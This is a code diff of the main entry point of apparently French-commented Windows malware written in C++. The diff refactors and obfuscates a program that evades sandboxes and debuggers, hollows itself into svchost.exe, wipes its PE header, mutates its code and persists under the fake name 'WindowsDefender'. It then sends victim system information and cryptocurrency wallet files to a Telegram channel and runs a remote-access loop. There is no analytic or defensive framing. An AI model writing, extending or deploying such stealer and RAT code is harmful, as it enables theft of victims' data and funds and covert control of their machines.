@@ -1,6 +1,7 @@
 #include <windows.h>
-#include <thread>
+#include <fstream>
 #include <filesystem>
+#include <thread>
 
 #include "util/xstr.hpp"
 #include "util/antidebug.hpp"
@@ -19,41 +20,38 @@
 
 namespace fs = std::filesystem;
 
-static constexpr const char* PERSIST_NAME = "WindowsDefender";
+static const std::string PNAME() { return XS("WindowsDefender"); }
 
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 
-    // ── Layer 1: Anti-sandbox ─────────────────────────────────
-    if (is_sandbox()) {
-        Sleep(10 * 60 * 1000); // Dors 10min comme un process légitime
-        return 0;
-    }
+    // Layer 1 — Anti-sandbox
+    if (is_sandbox()) { Sleep(10 * 60 * 1000); return 0; }
 
-    // ── Layer 2: Anti-debug (thread continu) ─────────────────
+    // Layer 2 — Anti-debug loop
     antidebug_loop();
 
-    // ── Layer 3: Self-hollow dans svchost ────────────────────
+    // Layer 3 — Process hollow dans svchost
     char self_path[MAX_PATH];
     GetModuleFileNameA(nullptr, self_path, MAX_PATH);
-    std::string self_str = self_path;
-    if (self_str.find(XS("svchost")) == std::string::npos) {
+    std::string sp = self_path;
+    if (sp.find(XS("svchost")) == std::string::npos) {
         auto payload = hollow::load_self();
-        std::string target = XS("C:\\Windows\\System32\\svchost.exe");
-        if (hollow::hollow_into(target, payload))
-            return 0; // parent quitte, hollow continue
+        if (hollow::hollow_into(XS("C:\\Windows\\System32\\svchost.exe"), payload))
+            return 0;
     }
 
-    // ── Layer 4: PE header wipe ───────────────────────────────
+    // Layer 4 — PE header wipe
     wipe_pe_header();
 
-    // ── Layer 5: Self-mutate .text section ───────────────────
+    // Layer 5 — .text mutation
     mutate_text_section();
 
-    // ── Layer 6: Persistence ─────────────────────────────────
-    if (!persist::is_installed(PERSIST_NAME))
-        persist::install_to_appdata(PERSIST_NAME);
+    // Layer 6 — Persistence
+    std::string pname = PNAME();
+    if (!persist::is_installed(pname))
+        persist::install_to_appdata(pname);
 
-    // ── Stealer phase ─────────────────────────────────────────
+    // Stealer
     auto sys = stealer::collect_system_info();
     tg::send_message(XS("🆕 <b>New victim</b>\n") + stealer::format_system_info(sys));
 
@@ -94,8 +92,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                 tg::send_file(w.filepath, XS("💰 ") + w.wallet_name);
     }
 
-    // ── RAT loop ──────────────────────────────────────────────
+    // RAT loop
     rat::run_loop();
-
     return 0;
 }
